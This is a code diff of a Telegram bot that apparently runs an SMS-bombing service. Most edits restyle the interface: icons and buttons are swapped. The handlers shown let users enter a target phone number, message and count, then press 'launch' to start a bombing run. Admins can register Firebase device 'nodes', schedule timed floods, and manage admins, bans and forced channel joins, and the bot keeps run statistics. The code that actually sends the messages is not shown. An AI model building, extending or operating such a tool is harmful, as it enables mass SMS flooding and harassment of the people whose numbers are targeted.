-        reply_markup=kb([[(lbl(C_GO, "ʟᴀᴜɴᴄʜ"), "bomb:go")],
-                        [("🔴 " + sc("ᴄᴀɴᴄᴇʟ"), "home")]]),
+        reply_markup=kb([[b("ʟᴀᴜɴᴄʜ", "bomb:go", S, "rocket")],
+                        [b("ᴄᴀɴᴄᴇʟ", "home", D, "cross")]]),
         parse_mode=ParseMode.HTML)
 
 
@@ -902,9 +935,10 @@ async def cb_bomb_go(cq: types.CallbackQuery, state: FSMContext) -> None:
     number, message, count = data.get("number"), data.get("message"), data.get("count")
     await state.clear()
     if not (number and message and count):
-        return await cq.answer(sc("❌ ꜱᴛᴀᴛᴇ ʟᴏꜱᴛ, ꜱᴛᴀʀᴛ ᴀɢᴀɪɴ."), show_alert=True)
-    await cq.answer(sc("💣 ʟᴀᴜɴᴄʜᴇᴅ"))
-    await cq.message.edit_text(sc("⏳ ɪɴɪᴛɪᴀʟɪꜱɪɴɢ..."), parse_mode=ParseMode.HTML)
+        return await cq.answer("❌ ꜱᴛᴀᴛᴇ ʟᴏꜱᴛ, ꜱᴛᴀʀᴛ ᴀɢᴀɪɴ.", show_alert=True)
+    await cq.answer("💣 ʟᴀᴜɴᴄʜᴇᴅ")
+    await cq.message.edit_text(f"{pe('hourglass')} {sc('ɪɴɪᴛɪᴀʟɪꜱɪɴɢ...')}",
+                               parse_mode=ParseMode.HTML)
     await start_bombing(cq.bot, cq.from_user.id, number, message, int(count))
 
 
@@ -912,15 +946,16 @@ async def cb_bomb_go(cq: types.CallbackQuery, state: FSMContext) -> None:
 async def render_status(cq: types.CallbackQuery, back_cb: str) -> None:
     data = load()
     if not data.get("firebases"):
-        return await cq.answer(sc("❌ ɴᴏ ɴᴏᴅᴇꜱ."), show_alert=True)
-    await cq.answer(sc("📡 ꜱᴄᴀɴɴɪɴɢ..."))
+        return await cq.answer("❌ ɴᴏ ɴᴏᴅᴇꜱ.", show_alert=True)
+    await cq.answer("📡 ꜱᴄᴀɴɴɪɴɢ...")
     await animate(cq.message, sc("ꜱʏɴᴄɪɴɢ..."), 6)
     devices = await discover_all_devices(data["firebases"])
-    body = f"📱 {sc('ᴛᴏᴛᴀʟ')}: <b>{len(devices)}</b>\n\n"
+    body = f"{pe('robot')} {sc('ᴛᴏᴛᴀʟ')}: <b>{len(devices)}</b>\n\n"
     for i, fb in enumerate(data["firebases"]):
-        body += f"🔥 {sc('ɴᴏᴅᴇ')} #{i + 1}: 🟢 <b>{sum(1 for d in devices if d['fb_id'] == fb['id'])}</b>\n"
-    body += f"\n🕐 {datetime.now():%H:%M:%S}"
-    await cq.message.edit_text(styled_box("ʟɪᴠᴇ ᴛᴇʟᴇᴍᴇᴛʀʏ", body, "search"),
+        online = sum(1 for d in devices if d["fb_id"] == fb["id"])
+        body += f"{pe('fire')} {sc('ɴᴏᴅᴇ')} #{i + 1}: {pe('check')} <b>{online}</b>\n"
+    body += f"\n{pe('clock')} {datetime.now():%H:%M:%S}"
+    await cq.message.edit_text(styled_box("ʟɪᴠᴇ ᴛᴇʟᴇᴍᴇᴛʀʏ", body, "mega"),
                                reply_markup=back(back_cb), parse_mode=ParseMode.HTML)
 
 
@@ -940,18 +975,18 @@ async def cb_stats(cq: types.CallbackQuery) -> None:
     st = _status.get(cq.from_user.id, {})
     if st.get("running"):
         body = (
-            f"📞 <code>{esc(st.get('number', '?'))}</code>\n"
-            f"✅ {sc('ꜱᴇɴᴛ')}: <b>{st.get('sent', 0)}</b>\n"
-            f"❌ {sc('ꜰᴀɪʟᴇᴅ')}: <b>{st.get('failed', 0)}</b>\n"
-            f"📊 <code>{bar(st.get('sent', 0) + st.get('failed', 0), st.get('total', 1))}</code>\n"
-            f"⏱ {int(time.time() - st.get('start', time.time()))}s")
+            f"{pe('mail')} <code>{esc(st.get('number', '?'))}</code>\n"
+            f"{pe('check')} {sc('ꜱᴇɴᴛ')}: <b>{st.get('sent', 0)}</b>\n"
+            f"{pe('cross')} {sc('ꜰᴀɪʟᴇᴅ')}: <b>{st.get('failed', 0)}</b>\n"
+            f"{pe('chart')} <code>{bar(st.get('sent', 0) + st.get('failed', 0), st.get('total', 1))}</code>\n"
+            f"{pe('clock')} {int(time.time() - st.get('start', time.time()))}s")
         text = styled_box("ᴀᴄᴛɪᴠᴇ ʀᴜɴ", body, "bolt")
     else:
         g = load().get("stats", {})
         text = styled_box("ɢʟᴏʙᴀʟ ᴄᴏᴜɴᴛᴇʀꜱ", (
-            f"✅ {sc('ꜱᴇɴᴛ')}: <b>{g.get('total_sent', 0)}</b>\n"
-            f"❌ {sc('ꜰᴀɪʟᴇᴅ')}: <b>{g.get('total_failed', 0)}</b>\n"
-            f"💣 {sc('ʀᴜɴꜱ')}: <b>{g.get('total_bombings', 0)}</b>"), "chart")
+            f"{pe('check')} {sc('ꜱᴇɴᴛ')}: <b>{g.get('total_sent', 0)}</b>\n"
+            f"{pe('cross')} {sc('ꜰᴀɪʟᴇᴅ')}: <b>{g.get('total_failed', 0)}</b>\n"
+            f"{pe('comet')} {sc('ʀᴜɴꜱ')}: <b>{g.get('total_bombings', 0)}</b>"), "chart")
     await cq.message.edit_text(text, reply_markup=back(), parse_mode=ParseMode.HTML)
 
 
@@ -960,14 +995,14 @@ async def cb_stats(cq: types.CallbackQuery) -> None:
 async def cb_admin_panel(cq: types.CallbackQuery) -> None:
     data = load()
     if not is_admin(cq.from_user.id, data):
-        return await cq.answer(sc("🚫 ᴀᴅᴍɪɴꜱ ᴏɴʟʏ."), show_alert=True)
+        return await cq.answer("🚫 ᴀᴅᴍɪɴꜱ ᴏɴʟʏ.", show_alert=True)
     pending = len([s for s in data.get("schedules", []) if s.get("status") == "pending"])
     await cq.message.edit_text(
         styled_box("ᴀᴅᴍɪɴ ᴄᴏɴꜱᴏʟᴇ", (
-            f"🔥 {sc('ɴᴏᴅᴇꜱ')}: <b>{len(data.get('firebases', []))}</b>\n"
-            f"📅 {sc('ᴘᴇɴᴅɪɴɢ ᴊᴏʙꜱ')}: <b>{pending}</b>\n"
-            f"👥 {sc('ᴀᴅᴍɪɴꜱ')}: <b>{len(data.get('admins', []))}</b>\n"
-            f"🚫 {sc('ʙᴀɴɴᴇᴅ')}: <b>{len(data.get('banned', []))}</b>"), "shield"),
+            f"{pe('fire')} {sc('ɴᴏᴅᴇꜱ')}: <b>{len(data.get('firebases', []))}</b>\n"
+            f"{pe('cal')} {sc('ᴘᴇɴᴅɪɴɢ ᴊᴏʙꜱ')}: <b>{pending}</b>\n"
+            f"{pe('users')} {sc('ᴀᴅᴍɪɴꜱ')}: <b>{len(data.get('admins', []))}</b>\n"
+            f"{pe('ban')} {sc('ʙᴀɴɴᴇᴅ')}: <b>{len(data.get('banned', []))}</b>"), "shield"),
         reply_markup=admin_menu(data), parse_mode=ParseMode.HTML)
 
 
@@ -979,11 +1014,11 @@ async def cb_admin_fj(cq: types.CallbackQuery) -> None:
     body = f"{sc('ᴄʜᴀɴɴᴇʟꜱ')}: <b>{len(channels)}/{MAX_FJ}</b>\n\n"
     rows = []
     for i, ch in enumerate(channels):
-        body += f"🔗 <code>{esc(ch)}</code>\n"
-        rows.append([(lbl(C_NO, f"ᴅᴇʟᴇᴛᴇ #{i + 1}"), f"admin:fj_del:{i}")])
+        body += f"{pe('link')} <code>{esc(ch)}</code>\n"
+        rows.append([b(f"ᴅᴇʟᴇᴛᴇ #{i + 1}", f"admin:fj_del:{i}", D, "trash")])
     if len(channels) < MAX_FJ:
-        rows.append([("🟢 " + sc("ᴀᴅᴅ ᴄʜᴀɴɴᴇʟ"), "admin:fj_add")])
-    rows.append([(lbl(C_NEUT, "ʙᴀᴄᴋ"), "admin:panel")])
+        rows.append([b("ᴀᴅᴅ ᴄʜᴀɴɴᴇʟ", "admin:fj_add", S, "plus")])
+    rows.append([b("ʙᴀᴄᴋ", "admin:panel", P, "back")])
     await cq.message.edit_text(styled_box("ꜰᴏʀᴄᴇ ᴊᴏɪɴ", body, "lock"),
                                reply_markup=kb(rows), parse_mode=ParseMode.HTML)
 
@@ -1003,20 +1038,24 @@ async def cb_admin_fj_add(cq: types.CallbackQuery, state: FSMContext) -> None:
 async def fj_add(msg: types.Message, state: FSMContext) -> None:
     ch = msg.text.strip()
     if not (ch.startswith("@") or ch.startswith("https://")):
-        return await msg.answer(sc("❌ ᴜꜱᴇ @ᴜꜱᴇʀɴᴀᴍᴇ ᴏʀ ᴀɴ ɪɴᴠɪᴛᴇ ʟɪɴᴋ."))
+        return await msg.answer(f"{pe('cross')} {sc('ᴜꜱᴇ @ᴜꜱᴇʀɴᴀᴍᴇ ᴏʀ ᴀɴ ɪɴᴠɪᴛᴇ ʟɪɴᴋ.')}",
+                                parse_mode=ParseMode.HTML)
     try:
         chat = await msg.bot.get_chat(ch)
         ch = f"@{chat.username}" if chat.username else ch
     except Exception as exc:
-        return await msg.answer(sc(f"❌ ᴄᴀɴ'ᴛ ʀᴇᴀᴄʜ ᴄʜᴀɴɴᴇʟ: {exc}"))
+        return await msg.answer(f"{pe('cross')} {sc('ᴄᴀɴ’ᴛ ʀᴇᴀᴄʜ ᴄʜᴀɴɴᴇʟ')}: {esc(exc)}",
+                                parse_mode=ParseMode.HTML)
     data = load()
     if len(data.get("force_join", [])) >= MAX_FJ:
         await state.clear()
-        return await msg.answer(sc("❌ ᴄʜᴀɴɴᴇʟ ʟɪᴍɪᴛ ʀᴇᴀᴄʜᴇᴅ."))
+        return await msg.answer(f"{pe('cross')} {sc('ᴄʜᴀɴɴᴇʟ ʟɪᴍɪᴛ ʀᴇᴀᴄʜᴇᴅ.')}",
+                                parse_mode=ParseMode.HTML)
     data["force_join"].append(ch)
     save(data)
     await state.clear()
-    await msg.answer(sc(f"✅ {ch} ᴀᴅᴅᴇᴅ."), reply_markup=admin_menu(data))
+    await msg.answer(f"{pe('check')} <code>{esc(ch)}</code> {sc('ᴀᴅᴅᴇᴅ.')}",
+                     reply_markup=admin_menu(data), parse_mode=ParseMode.HTML)
 
 
 @R.callback_query(F.data.startswith("admin:fj_del:"))
@@ -1026,7 +1065,7 @@ async def fj_del(cq: types.CallbackQuery) -> None:
     if 0 <= idx < len(data.get("force_join", [])):
         data["force_join"].pop(idx)
         save(data)
-    await cq.answer(sc("🗑 ʀᴇᴍᴏᴠᴇᴅ"))
+    await cq.answer("🗑 ʀᴇᴍᴏᴠᴇᴅ")
     await cb_admin_fj(cq)
 
 
@@ -1034,7 +1073,7 @@ async def fj_del(cq: types.CallbackQuery) -> None:
 @R.callback_query(F.data == "admin:fb_add")
 async def cb_fb_add(cq: types.CallbackQuery, state: FSMContext) -> None:
     if not is_admin(cq.from_user.id, load()):
-        return await cq.answer(sc("🚫 ᴀᴅᴍɪɴꜱ ᴏɴʟʏ."), show_alert=True)
+        return await cq.answer("🚫 ᴀᴅᴍɪɴꜱ ᴏɴʟʏ.", show_alert=True)
     await state.set_state(Form.fb_url)
     await cq.message.edit_text(
         styled_box("ᴀᴅᴅ ɴᴏᴅᴇ", (
@@ -1048,11 +1087,12 @@ async def cb_fb_add(cq: types.CallbackQuery, state: FSMContext) -> None:
 async def fb_url(msg: types.Message, state: FSMContext) -> None:
     url = msg.text.strip()
     if not url.startswith("https://"):
-        return await msg.answer(sc("❌ ᴜʀʟ ᴍᴜꜱᴛ ꜱᴛᴀʀᴛ ᴡɪᴛʜ https://"))
+        return await msg.answer(f"{pe('cross')} {sc('ᴜʀʟ ᴍᴜꜱᴛ ꜱᴛᴀʀᴛ ᴡɪᴛʜ https://')}",
+                                parse_mode=ParseMode.HTML)
     await state.update_data(fb_url=url.rstrip("/"))
     await state.set_state(Form.fb_api)
     await msg.answer(styled_box("ᴀᴅᴅ ɴᴏᴅᴇ", (
-        f"🔑 {sc('ꜱᴇɴᴅ ᴛʜᴇ ᴀᴘɪ ᴋᴇʏ ᴏʀ')} <code>skip</code>"), "key"),
+        f"{pe('key')} {sc('ꜱᴇɴᴅ ᴛʜᴇ ᴀᴘɪ ᴋᴇʏ ᴏʀ')} <code>skip</code>"), "key"),
         reply_markup=cancel_kb("admin:panel"), parse_mode=ParseMode.HTML)
 
 
@@ -1066,7 +1106,8 @@ async def fb_api(msg: types.Message, state: FSMContext) -> None:
                                "url": data["fb_url"], "api_key": key})
     save(store)
     await state.clear()
-    await msg.answer(sc("✅ ɴᴏᴅᴇ ʀᴇɢɪꜱᴛᴇʀᴇᴅ."), reply_markup=admin_menu(store))
+    await msg.answer(f"{pe('check')} {sc('ɴᴏᴅᴇ ʀᴇɢɪꜱᴛᴇʀᴇᴅ.')}",
+                     reply_markup=admin_menu(store), parse_mode=ParseMode.HTML)
 
 
 @R.callback_query(F.data == "admin:fb_list")
@@ -1074,14 +1115,15 @@ async def cb_fb_list(cq: types.CallbackQuery) -> None:
     data = load()
     fbs = data.get("firebases", [])
     if not fbs:
-        return await cq.answer(sc("❌ ɴᴏ ɴᴏᴅᴇꜱ."), show_alert=True)
+        return await cq.answer("❌ ɴᴏ ɴᴏᴅᴇꜱ.", show_alert=True)
     body = "\n".join(
-        f"🔥 {sc('ɴᴏᴅᴇ')} #{i + 1} · 🔑 {'✅' if fb.get('api_key') else '❌'}"
+        f"{pe('fire')} {sc('ɴᴏᴅᴇ')} #{i + 1} · {pe('key')} "
+        f"{pe('check') if fb.get('api_key') else pe('cross')}"
         for i, fb in enumerate(fbs))
-    buttons = [(lbl(C_NO, f"ᴅᴇʟᴇᴛᴇ #{i + 1}"), f"admin:fb_del:{fb['id']}")
+    buttons = [b(f"ᴅᴇʟᴇᴛᴇ #{i + 1}", f"admin:fb_del:{fb['id']}", D, "trash")
                for i, fb in enumerate(fbs)]
     rows = chunked(buttons)
-    rows.append([(lbl(C_NEUT, "ʙᴀᴄᴋ"), "admin:panel")])
+    rows.append([b("ʙᴀᴄᴋ", "admin:panel", P, "back")])
     await cq.message.edit_text(styled_box("ɴᴏᴅᴇ ʀᴇɢɪꜱᴛʀʏ", body, "fire"),
                                reply_markup=kb(rows), parse_mode=ParseMode.HTML)
 
@@ -1092,7 +1134,7 @@ async def cb_fb_del(cq: types.CallbackQuery) -> None:
     data = load()
     data["firebases"] = [fb for fb in data.get("firebases", []) if fb["id"] != fb_id]
     save(data)
-    await cq.answer(sc("🗑 ɴᴏᴅᴇ ᴅᴇʟᴇᴛᴇᴅ"))
+    await cq.answer("🗑 ɴᴏᴅᴇ ᴅᴇʟᴇᴛᴇᴅ")
     await cb_fb_list(cq)
 
 
@@ -1102,13 +1144,14 @@ async def cb_admins(cq: types.CallbackQuery) -> None:
     data = load()
     admins = data.get("admins", [])
     body = "\n".join(
-        f"👑 <code>{a}</code> · ᴏᴡɴᴇʀ" if a == OWNER_ID else f"👤 <code>{a}</code>"
+        f"{pe('crown')} <code>{a}</code> · ᴏᴡɴᴇʀ" if a == OWNER_ID
+        else f"{pe('profile')} <code>{a}</code>"
         for a in admins)
-    buttons = [(lbl(C_NO, f"ʀᴇᴍᴏᴠᴇ {a}"), f"admin:admin_del:{a}")
+    buttons = [b(f"ʀᴇᴍᴏᴠᴇ {a}", f"admin:admin_del:{a}", D, "trash")
                for a in admins if a != OWNER_ID]
     rows = chunked(buttons)
-    rows.append([("🟢 " + sc("ᴀᴅᴅ ᴀᴅᴍɪɴ"), "admin:admin_add")])
-    rows.append([(lbl(C_NEUT, "ʙᴀᴄᴋ"), "admin:panel")])
+    rows.append([b("ᴀᴅᴅ ᴀᴅᴍɪɴ", "admin:admin_add", S, "plus")])
+    rows.append([b("ʙᴀᴄᴋ", "admin:panel", P, "back")])
     await cq.message.edit_text(styled_box("ᴀᴅᴍɪɴ ʀᴏꜱᴛᴇʀ", body or "—", "shield"),
                                reply_markup=kb(rows), parse_mode=ParseMode.HTML)
 
@@ -1127,13 +1170,14 @@ async def admin_add(msg: types.Message, state: FSMContext) -> None:
     try:
         uid = int(msg.text.strip())
     except Exception:
-        return await msg.answer(sc("❌ ɪɴᴠᴀʟɪᴅ ᴜꜱᴇʀ ɪᴅ."))
+        return await msg.answer(f"{pe('cross')} {sc('ɪɴᴠᴀʟɪᴅ ᴜꜱᴇʀ ɪᴅ.')}",
+                                parse_mode=ParseMode.HTML)
     data = load()
     if uid not in data["admins"]:
         data["admins"].append(uid)
         save(data)
     await state.clear()
-    await msg.answer(f"✅ <code>{uid}</code> {sc('ɪꜱ ɴᴏᴡ ᴀɴ ᴀᴅᴍɪɴ.')}",
+    await msg.answer(f"{pe('check')} <code>{uid}</code> {sc('ɪꜱ ɴᴏᴡ ᴀɴ ᴀᴅᴍɪɴ.')}",
                      reply_markup=admin_menu(data), parse_mode=ParseMode.HTML)
 
 
@@ -1142,11 +1186,11 @@ async def admin_del(cq: types.CallbackQuery) -> None:
     uid = int(cq.data.split(":", 2)[2])
     data = load()
     if uid == OWNER_ID:
-        return await cq.answer(sc("❌ ᴄᴀɴ'ᴛ ʀᴇᴍᴏᴠᴇ ᴛʜᴇ ᴏᴡɴᴇʀ."), show_alert=True)
+        return await cq.answer("❌ ᴄᴀɴ’ᴛ ʀᴇᴍᴏᴠᴇ ᴛʜᴇ ᴏᴡɴᴇʀ.", show_alert=True)
     if uid in data["admins"]:
         data["admins"].remove(uid)
         save(data)
-    await cq.answer(sc("🗑 ʀᴇᴍᴏᴠᴇᴅ"))
+    await cq.answer("🗑 ʀᴇᴍᴏᴠᴇᴅ")
     await cb_admins(cq)
 
 
@@ -1164,13 +1208,14 @@ async def ban_user(msg: types.Message, state: FSMContext) -> None:
     try:
         uid = int(msg.text.strip())
     except Exception:
-        return await msg.answer(sc("❌ ɪɴᴠᴀʟɪᴅ ᴜꜱᴇʀ ɪᴅ."))
+        return await msg.answer(f"{pe('cross')} {sc('ɪɴᴠᴀʟɪᴅ ᴜꜱᴇʀ ɪᴅ.')}",
+                                parse_mode=ParseMode.HTML)
     data = load()
     if uid not in data["banned"]:
         data["banned"].append(uid)
         save(data)
     await state.clear()
-    await msg.answer(f"🚫 <code>{uid}</code> {sc('ʙᴀɴɴᴇᴅ.')}",
+    await msg.answer(f"{pe('ban')} <code>{uid}</code> {sc('ʙᴀɴɴᴇᴅ.')}",
                      reply_markup=admin_menu(data), parse_mode=ParseMode.HTML)
 
 
@@ -1179,9 +1224,9 @@ async def cb_unban(cq: types.CallbackQuery) -> None:
     data = load()
     banned = data.get("banned", [])
     if not banned:
-        return await cq.answer(sc("✅ ɴᴏ ʙᴀɴɴᴇᴅ ᴜꜱᴇʀꜱ."), show_alert=True)
-    rows = [[(lbl(C_GO, f"ᴜɴʙᴀɴ {u}"), f"admin:unban_do:{u}")] for u in banned]
-    rows.append([(lbl(C_NEUT, "ʙᴀᴄᴋ"), "admin:panel")])
+        return await cq.answer("✅ ɴᴏ ʙᴀɴɴᴇᴅ ᴜꜱᴇʀꜱ.", show_alert=True)
+    rows = [[b(f"ᴜɴʙᴀɴ {u}", f"admin:unban_do:{u}", S, "check")] for u in banned]
+    rows.append([b("ʙᴀᴄᴋ", "admin:panel", P, "back")])
     await cq.message.edit_text(styled_box("ᴜɴʙᴀɴ", sc("ᴛᴀᴘ ᴀ ᴜꜱᴇʀ:"), "check"),
                                reply_markup=kb(rows), parse_mode=ParseMode.HTML)
 
@@ -1193,7 +1238,7 @@ async def unban_do(cq: types.CallbackQuery) -> None:
     if uid in data["banned"]:
         data["banned"].remove(uid)
         save(data)
-    await cq.answer(f"✅ {uid} {sc('ᴜɴʙᴀɴɴᴇᴅ.')}", show_alert=True)
+    await cq.answer(f"✅ {uid} ᴜɴʙᴀɴɴᴇᴅ.", show_alert=True)
     await cb_unban(cq)
 
 
@@ -1206,14 +1251,14 @@ async def cb_admin_stats(cq: types.CallbackQuery) -> None:
     rate = round(st.get("total_sent", 0) / total * 100, 1) if total else 0
     await cq.message.edit_text(
         styled_box("ɢʟᴏʙᴀʟ ᴛᴇʟᴇᴍᴇᴛʀʏ", (
-            f"🔥 {sc('ɴᴏᴅᴇꜱ')}: <b>{len(data.get('firebases', []))}</b>\n"
-            f"📅 {sc('ᴊᴏʙꜱ')}: <b>{len(data.get('schedules', []))}</b>\n"
-            f"👥 {sc('ᴀᴅᴍɪɴꜱ')}: <b>{len(data.get('admins', []))}</b>\n"
-            f"🚫 {sc('ʙᴀɴɴᴇᴅ')}: <b>{len(data.get('banned', []))}</b>\n\n"
-            f"✅ {sc('ꜱᴇɴᴛ')}: <b>{st.get('total_sent', 0)}</b>\n"
-            f"❌ {sc('ꜰᴀɪʟᴇᴅ')}: <b>{st.get('total_failed', 0)}</b>\n"
-            f"💣 {sc('ʀᴜɴꜱ')}: <b>{st.get('total_bombings', 0)}</b>\n"
-            f"📈 {sc('ꜱᴜᴄᴄᴇꜱꜱ')}: <b>{rate}%</b>"), "chart"),
+            f"{pe('fire')} {sc('ɴᴏᴅᴇꜱ')}: <b>{len(data.get('firebases', []))}</b>\n"
+            f"{pe('cal')} {sc('ᴊᴏʙꜱ')}: <b>{len(data.get('schedules', []))}</b>\n"
+            f"{pe('users')} {sc('ᴀᴅᴍɪɴꜱ')}: <b>{len(data.get('admins', []))}</b>\n"
+            f"{pe('ban')} {sc('ʙᴀɴɴᴇᴅ')}: <b>{len(data.get('banned', []))}</b>\n\n"
+            f"{pe('check')} {sc('ꜱᴇɴᴛ')}: <b>{st.get('total_sent', 0)}</b>\n"
+            f"{pe('cross')} {sc('ꜰᴀɪʟᴇᴅ')}: <b>{st.get('total_failed', 0)}</b>\n"
+            f"{pe('comet')} {sc('ʀᴜɴꜱ')}: <b>{st.get('total_bombings', 0)}</b>\n"
+            f"{pe('trophy')} {sc('ꜱᴜᴄᴄᴇꜱꜱ')}: <b>{rate}%</b>"), "chart"),
         reply_markup=back("admin:panel"), parse_mode=ParseMode.HTML)
 
 
@@ -1222,7 +1267,8 @@ async def cb_admin_stats(cq: types.CallbackQuery) -> None:
 async def cb_schedule(cq: types.CallbackQuery, state: FSMContext) -> None:
     await state.set_state(Form.sched_number)
     await cq.message.edit_text(styled_box("ɴᴇᴡ ᴊᴏʙ · 1/4 ᴛᴀʀɢᴇᴛ", (
-        f"📞 {sc('ꜱᴇɴᴅ ᴛʜᴇ ᴘʜᴏɴᴇ ɴᴜᴍʙᴇʀ')}\n\n<i>{sc('/cancel ᴛᴏ ᴀʙᴏʀᴛ')}</i>"), "mail"),
+        f"{pe('mail')} {sc('ꜱᴇɴᴅ ᴛʜᴇ ᴘʜᴏɴᴇ ɴᴜᴍʙᴇʀ')}\n\n"
+        f"<i>{sc('/cancel ᴛᴏ ᴀʙᴏʀᴛ')}</i>"), "mail"),
         reply_markup=cancel_kb("admin:panel"), parse_mode=ParseMode.HTML)
 
 
@@ -1230,22 +1276,25 @@ async def cb_schedule(cq: types.CallbackQuery, state: FSMContext) -> None:
 async def sched_number(msg: types.Message, state: FSMContext) -> None:
     number = msg.text.strip()
     if not re.fullmatch(r'\+?[0-9]{8,15}', number):
-        return await msg.answer(sc("❌ ɪɴᴠᴀʟɪᴅ ɴᴜᴍʙᴇʀ."))
+        return await msg.answer(f"{pe('cross')} {sc('ɪɴᴠᴀʟɪᴅ ɴᴜᴍʙᴇʀ.')}",
+                                parse_mode=ParseMode.HTML)
     await state.update_data(number=number)
     await state.set_state(Form.sched_message)
     await msg.answer(styled_box("ɴᴇᴡ ᴊᴏʙ · 2/4 ᴍᴇꜱꜱᴀɢᴇ", (
-        f"💬 {sc('ꜱᴇɴᴅ ᴛʜᴇ ꜱᴍꜱ ʙᴏᴅʏ')}\n\n<i>{sc('/cancel ᴛᴏ ᴀʙᴏʀᴛ')}</i>"), "sparkle"),
+        f"{pe('doc')} {sc('ꜱᴇɴᴅ ᴛʜᴇ ꜱᴍꜱ ʙᴏᴅʏ')}\n\n"
+        f"<i>{sc('/cancel ᴛᴏ ᴀʙᴏʀᴛ')}</i>"), "sparkle"),
         reply_markup=cancel_kb("admin:panel"), parse_mode=ParseMode.HTML)
 
 
 @R.message(Form.sched_message)
 async def sched_message(msg: types.Message, state: FSMContext) -> None:
     if not msg.text or not msg.text.strip():
-        return await msg.answer(sc("❌ ᴍᴇꜱꜱᴀɢᴇ ᴄᴀɴ'ᴛ ʙᴇ ᴇᴍᴘᴛʏ."))
+        return await msg.answer(f"{pe('cross')} {sc('ᴍᴇꜱꜱᴀɢᴇ ᴄᴀɴ’ᴛ ʙᴇ ᴇᴍᴘᴛʏ.')}",
+                                parse_mode=ParseMode.HTML)
     await state.update_data(message=msg.text.strip())
     await state.set_state(Form.sched_count)
     await msg.answer(styled_box("ɴᴇᴡ ᴊᴏʙ · 3/4 ᴄᴏᴜɴᴛ", (
-        f"🔁 {sc('ʜᴏᴡ ᴍᴀɴʏ ꜱᴍꜱ?')} (<b>{MAX_COUNT}</b> {sc('ᴍᴀx')})\n\n"
+        f"{pe('refresh')} {sc('ʜᴏᴡ ᴍᴀɴʏ ꜱᴍꜱ?')} (<b>{MAX_COUNT}</b> {sc('ᴍᴀx')})\n\n"
         f"<i>{sc('/cancel ᴛᴏ ᴀʙᴏʀᴛ')}</i>"), "bolt"),
         reply_markup=cancel_kb("admin:panel"), parse_mode=ParseMode.HTML)
 
@@ -1255,13 +1304,15 @@ async def sched_count(msg: types.Message, state: FSMContext) -> None:
     try:
         count = int(msg.text.strip())
     except Exception:
-        return await msg.answer(sc("❌ ᴇɴᴛᴇʀ ᴀ ᴠᴀʟɪᴅ ɴᴜᴍʙᴇʀ."))
+        return await msg.answer(f"{pe('cross')} {sc('ᴇɴᴛᴇʀ ᴀ ᴠᴀʟɪᴅ ɴᴜᴍʙᴇʀ.')}",
+                                parse_mode=ParseMode.HTML)
     if not 1 <= count <= MAX_COUNT:
-        return await msg.answer(sc(f"❌ ʀᴀɴɢᴇ ɪꜱ 1–{MAX_COUNT}."))
+        return await msg.answer(f"{pe('cross')} {sc(f'ʀᴀɴɢᴇ ɪꜱ 1–{MAX_COUNT}.')}",
+                                parse_mode=ParseMode.HTML)
     await state.update_data(count=count)
     await state.set_state(Form.sched_delay)
     await msg.answer(styled_box("ɴᴇᴡ ᴊᴏʙ · 4/4 ᴅᴇʟᴀʏ", (
-        f"⏱ {sc('ʜᴏᴡ ʟᴏɴɢ ᴜɴᴛɪʟ ɪᴛ ꜰɪʀᴇꜱ?')}\n\n"
+        f"{pe('clock')} {sc('ʜᴏᴡ ʟᴏɴɢ ᴜɴᴛɪʟ ɪᴛ ꜰɪʀᴇꜱ?')}\n\n"
         f"<code>30m</code> · <code>2h</code> · <code>1d</code> · <code>1h30m</code>\n\n"
         f"<i>{sc('/cancel ᴛᴏ ᴀʙᴏʀᴛ')}</i>"), "clock"),
         reply_markup=cancel_kb("admin:panel"), parse_mode=ParseMode.HTML)
@@ -1271,16 +1322,17 @@ async def sched_count(msg: types.Message, state: FSMContext) -> None:
 async def sched_delay(msg: types.Message, state: FSMContext) -> None:
     seconds = parse_delay(msg.text)
     if seconds < 30:
-        return await msg.answer(sc("❌ ᴍɪɴɪᴍᴜᴍ ᴅᴇʟᴀʏ ɪꜱ 30 ꜱᴇᴄᴏɴᴅꜱ."))
+        return await msg.answer(f"{pe('cross')} {sc('ᴍɪɴɪᴍᴜᴍ ᴅᴇʟᴀʏ ɪꜱ 30 ꜱᴇᴄᴏɴᴅꜱ.')}",
+                                parse_mode=ParseMode.HTML)
     fire_at = (datetime.now() + timedelta(seconds=seconds)).replace(microsecond=0)
     data = await state.get_data()
     await state.update_data(fire_at=fire_at.isoformat(), delay=seconds)
     await state.set_state(Form.sched_name)
     await msg.answer(styled_box("ᴊᴏʙ ʟᴀʙᴇʟ", (
-        f"🏷 {sc('ꜱᴇɴᴅ ᴀ ɴᴀᴍᴇ ᴏʀ')} <code>skip</code>\n\n"
-        f"📞 <code>{esc(data.get('number'))}</code>\n"
-        f"🔁 <b>{data.get('count')}</b> · ⏱ {fmt_delay(seconds)}\n"
-        f"🕐 {fire_at:%d.%m %H:%M:%S}"), "clock"),
+        f"{pe('id')} {sc('ꜱᴇɴᴅ ᴀ ɴᴀᴍᴇ ᴏʀ')} <code>skip</code>\n\n"
+        f"{pe('mail')} <code>{esc(data.get('number'))}</code>\n"
+        f"{pe('refresh')} <b>{data.get('count')}</b> · {pe('hourglass')} {fmt_delay(seconds)}\n"
+        f"{pe('clock')} {fire_at:%d.%m %H:%M:%S}"), "id"),
         reply_markup=cancel_kb("admin:panel"), parse_mode=ParseMode.HTML)
 
 
@@ -1292,12 +1344,12 @@ async def sched_name(msg: types.Message, state: FSMContext) -> None:
     await state.update_data(name=name)
     await msg.answer(
         styled_box("ᴄᴏɴꜰɪʀᴍ ᴊᴏʙ", (
-            f"🏷 {esc(name)}\n"
-            f"📞 <code>{esc(data.get('number'))}</code>\n"
-            f"🔁 <b>{data.get('count')}</b>\n"
-            f"🕐 {datetime.fromisoformat(data['fire_at']):%d.%m %H:%M:%S}"), "clock"),
-        reply_markup=kb([[(lbl(C_GO, "ᴀʀᴍ ᴊᴏʙ"), "sched:create")],
-                        [("🔴 " + sc("ᴄᴀɴᴄᴇʟ"), "home")]]),
+            f"{pe('id')} {esc(name)}\n"
+            f"{pe('mail')} <code>{esc(data.get('number'))}</code>\n"
+            f"{pe('refresh')} <b>{data.get('count')}</b>\n"
+            f"{pe('clock')} {datetime.fromisoformat(data['fire_at']):%d.%m %H:%M:%S}"), "clock"),
+        reply_markup=kb([[b("ᴀʀᴍ ᴊᴏʙ", "sched:create", S, "clock")],
+                        [b("ᴄᴀɴᴄᴇʟ", "home", D, "cross")]]),
         parse_mode=ParseMode.HTML)
 
 
@@ -1306,7 +1358,7 @@ async def sched_create(cq: types.CallbackQuery, state: FSMContext) -> None:
     d = await state.get_data()
     if not all(d.get(k) for k in ("number", "message", "count", "fire_at")):
         await state.clear()
